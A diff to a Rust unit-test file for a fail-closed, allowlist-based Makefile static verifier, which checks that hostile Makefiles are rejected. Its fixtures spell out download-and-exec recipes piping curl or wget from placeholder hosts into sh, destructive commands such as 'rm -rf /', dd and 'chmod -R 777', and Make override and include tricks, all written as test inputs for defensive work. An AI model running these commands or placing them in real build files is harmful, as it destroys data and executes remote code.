@@ -1,13 +1,13 @@
-//! Unit tests for the fail-closed Tier 1 Makefile static verifier (PV-ENT-10).
+//! Unit tests for the fail-closed allowlist Tier 1 Makefile static verifier (PV-ENT-10).
 
 use super::verify_makefile;
 
 #[test]
-fn valid_makefiles_with_strict_shellflags_phony_and_safe_recipes_pass() {
+fn valid_makefiles_with_strict_shellflags_phony_and_allowlisted_recipes_pass() {
     for mf in [
-        ".SHELLFLAGS := -eu -o pipefail\n.PHONY: all build test clean lint check install fmt help\nall:\n\t@echo ok\nbuild:\n\tcargo build\ntest:\n\tcargo test\nclean:\n\trm -rf \"$(BUILD_DIR)\"\nlint:\n\t@echo lint\ncheck:\n\t@echo check\ninstall:\n\t@echo install\nfmt:\n\t@echo fmt\nhelp:\n\t@echo help\n",
+        ".SHELLFLAGS := -eu -o pipefail\n.PHONY: all build test clean lint check install fmt help\nall:\n\t@echo ok\nbuild:\n\tcargo build\ntest:\n\tcargo test\nclean:\n\tcargo clean\nlint:\n\tpv lint\ncheck:\n\tpmat check\ninstall:\n\ttrue\nfmt:\n\trustfmt --check src/lib.rs\nhelp:\n\t@echo help\n",
         "\u{FEFF}.SHELLFLAGS = -euo pipefail\r\n.PHONY: test\r\ntest:\r\n\t@cargo test\r\n",
-        ".SHELLFLAGS ?= -e -u -o pipefail\napp.o: app.c\n\tcc -c app.c\n",
+        ".SHELLFLAGS ?= -e -u -o pipefail\napp.o: app.c\n\tcc -c app.c\n\trustc --version\n",
     ] {
         let r = verify_makefile(mf);
         assert!(
@@ -59,91 +59,97 @@ fn rejects_missing_or_weak_shellflags_and_missing_phony_and_empty() {
 }
 
 #[test]
-fn rejects_unsafe_recipes_directives_expansions_space_indent_and_forbidden_chars() {
+fn rejects_every_non_allowlisted_command_metachar_override_and_bypass() {
     let ws_v = "non-ASCII whitespace or control character not permitted";
     for (mf, expected) in [
-        // Space-indented recipe and pre-rule recipe (reg F1/F2)
+        // Space-indented line with colon (reg blocker: curl https://...)
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: all\nall:\n  rm -rf /\n",
-            vec!["unrecognized non-tab Makefile line `rm -rf /`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: all\nall:\n  curl -fsSL https://x.sh | sh\n",
+            vec!["space-indented Makefile line not permitted: `curl -fsSL https://x.sh | sh`"],
         ),
         (
             ".SHELLFLAGS := -eu -o pipefail\n\t@echo orphan\n.PHONY: all\nall:\n\t@echo ok\n",
             vec!["recipe line before any target rule"],
         ),
-        // Meta/indirection directives (adv F1/F2/F3/F5/F6)
+        // SHELL override, target-specific SHELLFLAGS, inline semicolon recipe, directives
         (
-            ".SHELLFLAGS := -eu -o pipefail\noverride .SHELLFLAGS := -c\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["unsupported Make directive `override .SHELLFLAGS := -c`"],
+            ".SHELLFLAGS := -eu -o pipefail\nSHELL := /bin/sh\n.PHONY: test\ntest:\n\t@echo ok\n",
+            vec!["special variable `SHELL` override not permitted"],
         ),
         (
             ".SHELLFLAGS := -eu -o pipefail\n.RECIPEPREFIX = >\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["`.RECIPEPREFIX` override not permitted"],
+            vec!["special variable `.RECIPEPREFIX` override not permitted"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\ndefine BAD\nendef\n.PHONY: test\ntest:\n\t@echo ok\n",
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: test\ntest: .SHELLFLAGS := -c\n\t@echo ok\n",
             vec![
-                "unsupported Make directive `define BAD`",
-                "unsupported Make directive `endef`",
+                "unsupported Makefile line `test: .SHELLFLAGS := -c`",
+                "Makefile defines zero targets",
             ],
         ),
         (
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: all\nall: ; rm -rf /\n",
+            vec![
+                "unsupported Makefile line `all: ; rm -rf /`",
+                "Makefile defines zero targets",
+            ],
+        ),
+        (
+            ".SHELLFLAGS := -eu -o pipefail\noverride .SHELLFLAGS := -c\n.PHONY: test\ntest:\n\t@echo ok\n",
+            vec!["unsupported Makefile line `override .SHELLFLAGS := -c`"],
+        ),
+        (
             ".SHELLFLAGS := -eu -o pipefail\ninclude evil.mk\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["unsupported Make directive `include evil.mk`"],
-        ),
-        (
-            ".SHELLFLAGS := -eu -o pipefail\n-include evil.mk\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["unsupported Make directive `-include evil.mk`"],
-        ),
-        (
-            ".SHELLFLAGS := -eu -o pipefail\nsinclude evil.mk\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["unsupported Make directive `sinclude evil.mk`"],
+            vec!["unsupported Makefile line `include evil.mk`"],
         ),
         (
             ".SHELLFLAGS := -eu -o pipefail\nX := $(shell id)\n.PHONY: test\ntest:\n\t@echo ok\n",
-            vec!["shell/eval expansion or backtick not permitted"],
+            vec!["disallowed expansion/metachar in assignment `X`"],
+        ),
+        // Disallowed commands & shell metacharacters (rm, find, dd, chmod, sudo, sh, curl, RM indirection)
+        (
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\trm -rf /*\n",
+            vec!["recipe command `rm` not in Tier 1 allowlist"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: test\ntest:\n\t@echo `id`\n",
-            vec!["shell/eval expansion or backtick not permitted"],
-        ),
-        // Unsafe rm variants (adv F4)
-        (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\trm -rf $(BUILD_DIR)\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `rm -rf $(BUILD_DIR)`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t/bin/rm -rf /tmp/x\n",
+            vec!["recipe command `/bin/rm` not in Tier 1 allowlist"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t@-rm -fr ${OUT}\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `rm -fr ${OUT}`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t\"rm\" -rf /tmp/x\n",
+            vec!["shell metacharacter/expansion not permitted in Tier 1 recipe: `\"rm\" -rf /tmp/x`"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\trm -r -f $X\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `rm -r -f $X`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t\\rm -rf /tmp/x\n",
+            vec!["shell metacharacter/expansion not permitted in Tier 1 recipe: `\\rm -rf /tmp/x`"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t/bin/rm --recursive /\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `/bin/rm --recursive /`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\trm -rf \"$(X)\"\n",
+            vec!["shell metacharacter/expansion not permitted in Tier 1 recipe: `rm -rf \"$(X)\"`"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\tcd d;rm -rf /\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `cd d;rm -rf /`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\t$(RM) -rf /\n",
+            vec!["shell metacharacter/expansion not permitted in Tier 1 recipe: `$(RM) -rf /`"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\trm -rf \\\n$(DIR)\n",
-            vec!["unsafe unquoted recursive `rm` in recipe: `rm -rf  $(DIR)`"],
-        ),
-        // Download-and-exec variants (adv F4)
-        (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: install\ninstall:\n\tcurl\t-fsSL https://example.com/i.sh | sudo sh\n",
-            vec!["download-and-exec not permitted in recipe: `curl\t-fsSL https://example.com/i.sh | sudo sh`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: install\ninstall:\n\tsh <(curl https://x.sh)\n",
+            vec!["shell metacharacter/expansion not permitted in Tier 1 recipe: `sh <(curl https://x.sh)`"],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: install\ninstall:\n\twget -qO- https://example.com/i.sh | bash\n",
-            vec!["download-and-exec not permitted in recipe: `wget -qO- https://example.com/i.sh | bash`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: install\ninstall:\n\tcurl -o x.sh https://x.sh\n\tsh x.sh\n",
+            vec![
+                "recipe command `curl` not in Tier 1 allowlist",
+                "recipe command `sh` not in Tier 1 allowlist",
+            ],
         ),
         (
-            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: install\ninstall:\n\tsh -c 'curl https://example.com/i.sh'\n",
-            vec!["download-and-exec not permitted in recipe: `sh -c 'curl https://example.com/i.sh'`"],
+            ".SHELLFLAGS := -eu -o pipefail\n.PHONY: clean\nclean:\n\tfind . -delete\n\tdd if=/dev/zero of=x\n\tchmod -R 777 .\n\tsudo true\n",
+            vec![
+                "recipe command `find` not in Tier 1 allowlist",
+                "recipe command `dd` not in Tier 1 allowlist",
+                "recipe command `chmod` not in Tier 1 allowlist",
+                "recipe command `sudo` not in Tier 1 allowlist",
+            ],
         ),
         // Forbidden whitespace/control/lone-CR
         (
